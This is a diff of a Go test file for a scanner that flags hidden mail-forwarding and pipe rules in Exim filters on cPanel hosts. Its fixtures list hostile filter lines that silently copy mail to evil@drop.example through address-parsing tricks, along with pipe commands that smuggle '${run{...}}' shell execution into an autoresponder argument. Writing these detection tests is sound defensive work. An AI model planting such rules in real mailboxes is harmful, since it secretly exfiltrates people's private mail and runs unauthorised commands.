@@ -53,6 +53,10 @@ func TestEximFilterHiddenDestinationsAreReported(t *testing.T) {
 		"trusted header":   {`pipe "/usr/local/cpanel/bin/autorespond $h_x-to:"`, pipe},
 		"trusted escape":   {`pipe "/usr/local/cpanel/bin/autorespond \"\\x24{run{/home/u/x.sh}}\""`, pipe},
 		"trusted literal":  {`pipe "/usr/local/cpanel/bin/autorespond \"\\N\\x24{run{/home/u/x.sh}}\""`, pipe},
+		"local comment":    {`unseen deliver "bob@example.com (Bob)"`, exfil}, // unproven
+		"name and comment": {`unseen deliver "x <evil@drop.example> (@example.com"`, exfil},
+		"source route":     {`unseen deliver "@example.com,@example.com:evil@drop.example"`, exfil},
+		"like a pipe":      {`unseen deliver "|/x@drop.example"`, exfil},
 		"unmatched quote":  {`unseen deliver "b\"@drop.example (@example.com"`, exfil},
 		"own local part":   {`unseen deliver "$local_part@drop.example"`, exfil},
 		"own domain part":  {`unseen deliver "$local_part@$domain.drop.example"`, exfil},
@@ -93,7 +97,7 @@ func TestEximFilterHiddenDestinationsAreReported(t *testing.T) {
 		"domain data":    `unseen deliver "$local_part_data@$domain_data"`,
 		"local suffix":   `unseen deliver "${local_part}-archive"`,
 		"cPanel folder":  `deliver "\"$local_part+Junk\"@$domain"`,
-		"own comment":    `unseen deliver "bob@example.com (Bob)"`,
+		"own name":       `unseen deliver "Bob <bob@example.com>"`,
 		"real comment":   "# deliver evil@drop.example\nsave \"$home/mail/x\" # pipe \"/x\"",
 		"autoresponder":  `pipe "/usr/local/cpanel/bin/autorespond bob@example.com /home/u/.autorespond"`,
 		"own responder":  `pipe "/usr/local/cpanel/bin/autorespond $local_part@${domain} /home/u/.autorespond"`,
@@ -101,8 +105,10 @@ func TestEximFilterHiddenDestinationsAreReported(t *testing.T) {
 		"vacation":       `if personal then mail to $reply_address subject "Re: $h_subject:" text "deliver \"evil@drop.example\"" once $home/.v endif`,
 	} {
 		t.Run("quiet "+name, func(t *testing.T) {
-			if got := scoreFilterRules(mustParseEximFilter(t, script), mb, local, nil); len(got) != 0 {
-				t.Fatalf("findings = %+v", got)
+			for _, mb := range []filterMailbox{mb, {localPart: "*", domain: "example.com"}} {
+				if got := scoreFilterRules(mustParseEximFilter(t, script), mb, local, nil); len(got) != 0 {
+					t.Fatalf("%s: findings = %+v", mb, got)
+				}
 			}
 		})
 	}
@@ -129,16 +135,18 @@ func TestEximForwardKeepsCopyOnlyWhenProven(t *testing.T) {
 	const deliver = "unseen deliver evil@drop.example "
 	for script, want := range map[string]bool{
 		deliver: true,
-		deliver + `logfile /home/u/l logwrite "x"`:                  true,
-		deliver + `mail to $reply_address text "away"`:              true,
-		deliver + `finish`:                                          true,
-		deliver + `unseen save /tmp/x`:                              true,
-		deliver + `unseen save /dev/null`:                           true,
-		deliver + `save "$home/mail/example.com/bob/.Archive/" 660`: true,
-		deliver + `save ${home}/mail/$domain/${local_part}/`:        true,
-		deliver + `save /home/u/mail/example.com/bob/`:              true,
-		deliver + `deliver "\"$local_part+Archive\"@$domain"`:       true,
-		deliver + `deliver Bob@Example.com`:                         true,
+		deliver + `logfile /home/u/l logwrite "x"`:                           true,
+		deliver + `mail to $reply_address text "away"`:                       true,
+		deliver + `finish`:                                                   true,
+		deliver + `unseen save /tmp/x`:                                       true,
+		deliver + `unseen save /dev/null`:                                    true,
+		deliver + `save "$home/mail/example.com/bob/.Archive/" 660`:          true,
+		deliver + `save ${home}/mail/$domain/${local_part}/`:                 true,
+		deliver + `save $home/mail/$domain/${lc:$local_part}/`:               true,
+		deliver + `save $home/mail/$domain/${quote_local_part:$local_part}/`: true,
+		deliver + `save /home/u/mail/example.com/bob/`:                       true,
+		deliver + `deliver "\"$local_part+Archive\"@$domain"`:                true,
+		deliver + `deliver Bob@Example.com`:                                  true,
 		// A folder of another mailbox, or one the owner's mail program does not show.
 		deliver + `save ${home}/mail/inbox`:                                                   false,
 		deliver + `save $home/mail/example.com/other/`:                                        false,
